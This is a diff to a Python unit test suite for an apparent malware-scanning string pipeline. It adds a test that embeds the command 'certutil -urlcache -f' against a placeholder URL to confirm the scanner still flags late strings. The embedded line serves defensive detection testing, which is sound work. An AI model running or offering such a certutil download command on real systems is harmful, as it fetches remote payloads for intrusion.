@@ -99,8 +99,7 @@ class StringPipelineTests(unittest.TestCase):
                 self.assertEqual(report['properties']['strings'], report['pe']['strings'])
 
     def test_analysis_length_and_string_count_limits_mark_partial(self):
-        tails = [b'A' * (MAX_ANALYSIS_STRING_BYTES + 1),
-                 b'benign-string\0' * (MAX_STRINGS // 2 + 1)]
+        tails = [b'A' * (MAX_ANALYSIS_STRING_BYTES + 1)]
         for tail in tails:
             with self.subTest(size=len(tail)):
                 report = self.scan(tail)
@@ -110,3 +109,12 @@ class StringPipelineTests(unittest.TestCase):
                 self.assertEqual(report['verdict'], 'недостаточно данных')
                 self.assertTrue(report['limits'])
                 self.assertTrue(any('не проверена' in note for note in report['context_notes']))
+
+    def test_display_limit_does_not_hide_late_content(self):
+        tail = b'benign-string\0' * 1000 + b'certutil -urlcache -f https://late.example.test/file\0'
+        report = self.scan(tail)
+        self.assertEqual(report['stages']['strings'], 'completed')
+        self.assertTrue(any(f['rule'] == 'CONTEXT_SYSTEM_TOOL' for f in report['findings']))
+        self.assertLessEqual(len(report['properties']['strings']), MAX_STRINGS)
+        self.assertGreater(report['properties']['string_count'], 1000)
+        self.assertTrue(any(i['value'] == 'https://late.example.test/file' for i in report['properties']['indicators']))
